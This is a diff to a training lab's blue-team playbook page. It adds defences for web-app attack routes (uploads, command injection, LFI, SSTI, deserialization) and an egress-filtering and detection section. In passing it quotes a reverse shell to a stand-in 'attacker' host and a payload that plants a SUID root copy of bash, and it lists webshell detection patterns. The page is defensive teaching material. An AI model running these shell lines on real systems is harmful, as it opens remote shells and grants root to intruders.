@@ -1,6 +1,8 @@
 # Blue-Team Playbook
 
-You have worked all four chapters as the attacker. This page flips the chair around. Every technique in [[Chapter-01-Overview]], [[Chapter-02-Overview]], [[Chapter-03-Overview]], and [[Chapter-04-Overview]] has a mirror-image defence, and almost all of them boil down to the same three habits: **inventory what root touches, lock down the perms on those things, and watch for writes you did not authorise.**
+You have worked all five chapters as the attacker. This page flips the chair around. Every technique in [[Chapter-01-Overview]], [[Chapter-02-Overview]], [[Chapter-03-Overview]], and [[Chapter-04-Overview]] has a mirror-image defence, and almost all of the **privesc** ones boil down to the same three habits: **inventory what root touches, lock down the perms on those things, and watch for writes you did not authorise.**
+
+[[Chapter-09-Overview]] is the odd one out: it is the *perimeter*, not privesc. There the attacker starts outside with a browser, so the defence is a different discipline — **validate and encode everything that crosses a trust boundary, and keep the web user boxed in.** Section 7 covers it.
 
 This page is the daily checklist, and it is where every station page sends you for the detect-and-fix recipe. Read it top-to-bottom the first time, then keep it open as a reference.
 
@@ -281,7 +283,101 @@ If an `ls -la` of these paths looks like the "after" column, every attack from a
 
 ---
 
-## 6. Incident response: the `/tmp/rootbash` canary
+## 6. The web perimeter — initial access (Chapter 09)
+
+Chapters 01–04 assume the attacker is already inside. [[Chapter-09-Overview]] is how they *get* inside: six bugs in the "Hollow Share" PHP app, each ending in a reverse shell as `www-data`, then `sudo php` to root. The defence is a different muscle — **treat every byte of user input as hostile until validated, and box the web user in** — but it closes the whole chapter at the perimeter.
+
+### 6a. The one rule per route
+
+| Route | Root cause | The fix that kills it |
+|-------|-----------|-----------------------|
+| A Unrestricted upload | file saved into a code-executing webroot dir | store uploads **outside** the docroot; serve as attachments; no PHP engine on the upload path |
+| B Upload filter bypass | deny-list + client `Content-Type` | **allow-list** `jpg/png/gif`, **re-encode** the image, random server-chosen name; `AllowOverride None`; drop `AddHandler` |
+| C Command injection | user input concatenated into a shell | don't shell out; pass **argv arrays** (`proc_open([...])`); strict input validation |
+| D LFI → RCE | `include()` of user input | **allow-list** page names; `allow_url_include=Off`, `allow_url_fopen=Off`; tight `open_basedir`; `0640` logs in a `0750` dir |
+| E SSTI (Twig) | user input compiled as a template | pass input as a **render variable**, never build template source; `SandboxExtension` if dynamic templates are unavoidable |
+| F Insecure deserialization | `unserialize()` of a cookie | use `json_decode`; if not, `unserialize($d,['allowed_classes'=>[...]])` + HMAC-sign the blob |
+| ★ Capstone | web user may `sudo php` | never grant the web user `sudo` on an interpreter; one argument-validated root wrapper, or a queue + service account |
+
+### 6b. Upload hardening (Routes A & B)
+
+The three habits that make an uploader safe, in order of importance:
+
+1. **Store outside the document root.** `/var/lib/hollow/uploads`, never `/var/www/html/...`. Serve files back through a script that sets `Content-Disposition: attachment` and a fixed `Content-Type` — the web server must never be asked to *execute* an upload.
+2. **No code execution on the upload path.** If it must live under the docroot, disable PHP there:
+   ```apache
+   <Directory /var/www/html/uploads>
+       php_admin_flag engine Off
+       AllowOverride None
+       <FilesMatch "\.(?i:ph(p[0-9]?|tml|ar|ps|t))$">
+           Require all denied
+       </FilesMatch>
+   </Directory>
+   ```
+   and mount the upload filesystem `noexec` where you can.
+3. **Allow-list and re-encode.** Accept exactly the extensions you mean, verify the magic bytes *and* re-encode the image server-side (GD/Imagick) — re-encoding strips an embedded `<?php` payload. Assign a random server-chosen filename and extension; never trust the client's name, extension, or `Content-Type`.
+
+### 6c. Input validation and no-shell exec (Routes C, D, E, F)
+
+- **Never hand user input to a shell.** Use library calls, or `proc_open`/`pcntl_exec` with an **argument array** so there is no `/bin/sh -c` to re-parse. If you truly must build a string, `escapeshellarg()` every piece — but argv arrays are safer.
+- **Never `include`/`require` user input.** Map a parameter to an allow-list of known files and include only the resolved value.
+- **Never compile user input as a template.** Render templates with user input as *data* (`render('t.twig', ['name'=>$name])`).
+- **Never `unserialize()` untrusted bytes.** Prefer `json_decode`; otherwise pass `allowed_classes` and sign the payload.
+- Validate on a **positive** model (what is allowed), reject everything else, and encode on output.
+
+### 6d. Defence in depth — `disable_functions` and friends
+
+Make a webshell useless even if one slips in. In `php.ini`:
+
+```ini
+disable_functions = system,exec,shell_exec,passthru,popen,proc_open,pcntl_exec,proc_nice,dl
+allow_url_include = Off
+allow_url_fopen = Off
+open_basedir = /var/www/html:/var/lib/hollow/uploads:/tmp
+expose_php = Off
+display_errors = Off          ; (this lab leaves it On to help learners)
+```
+
+Run PHP under **php-fpm as a dedicated low-privilege user** (not a shared `www-data` that can `sudo`), with `ProtectSystem=strict`/`NoNewPrivileges=true` on the systemd unit. A webshell that can't call `system()` and can't read outside `open_basedir` is a dead end.
+
+### 6e. Kill the reverse shell with egress filtering
+
+Every route in Chapter 09 ends with the box dialling **out** to the attacker. Web and app servers almost never need to open arbitrary outbound connections — so deny them:
+
+```bash
+# default-deny egress; allow only what the app legitimately needs (DNS, your DB, updates)
+iptables -A OUTPUT -m owner --uid-owner www-data -p tcp --dport 53 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner www-data -p udp --dport 53 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner www-data -d <db-host> -p tcp --dport 5432 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner www-data -j REJECT
+```
+
+With outbound locked down, `bash -i >& /dev/tcp/attacker/4444` connects to nothing. Pair it with egress monitoring: a web user making an outbound TCP connection to a random high port is an incident.
+
+### 6f. Detection one-liners
+
+```bash
+# webshells: PHP that calls a dangerous sink, anywhere in the webroot
+grep -rlnE '\b(system|exec|shell_exec|passthru|eval|assert)\s*\(' /var/www
+
+# freshly written scripts under the webroot (last 60 min)
+find /var/www -mmin -60 -type f \( -name '*.php' -o -name '*.pht*' -o -name '*.phar' \)
+
+# log poisoning in progress: PHP tags in the access log
+grep -F '<?php' /var/log/apache2/access.log
+
+# an uploaded .htaccess (Route B) — never legitimate in an upload dir
+find /var/www -name '.htaccess' -newermt '-1 day'
+
+# the capstone grant
+grep -rE 'NOPASSWD' /etc/sudoers /etc/sudoers.d        # www-data on php/python/perl = finding
+```
+
+Feed these into auditd (section 3) with a watch on the webroot and upload dirs (`-w /var/www -p wa -k web_write`), and ship the logs off-host.
+
+---
+
+## 7. Incident response: the `/tmp/rootbash` canary
 
 The cron chapter (02) and the PATH chapter (04) both end with the same payload — a privileged job the attacker steered runs `cp /bin/bash /tmp/rootbash && chmod 6777 /tmp/rootbash` (some writeups shorten the name to `/tmp/rb`). The sudo chapter (03) usually drops you straight into an interactive root shell, but the same canary turns up wherever the exploit is a background job rather than a live session. That artefact is distinctive — a SUID root copy of bash anywhere under `/tmp` has no legitimate use case. If you see one, assume privilege compromise and work this checklist:
 
@@ -307,4 +403,4 @@ The cron chapter (02) and the PATH chapter (04) both end with the same payload �
 5. **Review auditd.** `ausearch -k cron_edit -ts recent`, `ausearch -k script_edit -ts recent`, `ausearch -k setuid_bit_set -ts recent`. These are the keys you set up in section 3 — now they earn their keep.
 6. **Rotate secrets and rebuild.** SSH host keys, any secret in `/etc` or `/root`, any API token the box held. A rooted box is not patched — it is replaced. In the lab that is one `docker compose up -d --build --force-recreate <target>` (`target-suid`, `target-cron`, `target-sudo`, or `target-path`); in production it is a reinstall from trusted media.
 
-For the deeper "why" on any station, go back to [[Chapter-01-Overview]], [[Chapter-02-Overview]], [[Chapter-03-Overview]], or [[Chapter-04-Overview]]. For the quick-reference primitive tables, see [[SUID-Privesc-Reference]] and [[Cron-Privesc-Reference]]. If a term in this page is new, [[Glossary]] has the one-line definition.
+For the deeper "why" on any station, go back to [[Chapter-01-Overview]], [[Chapter-02-Overview]], [[Chapter-03-Overview]], [[Chapter-04-Overview]], or [[Chapter-09-Overview]]. For the quick-reference primitive tables, see [[SUID-Privesc-Reference]], [[Cron-Privesc-Reference]], and [[Reverse-Shell-Reference]]. If a term in this page is new, [[Glossary]] has the one-line definition.
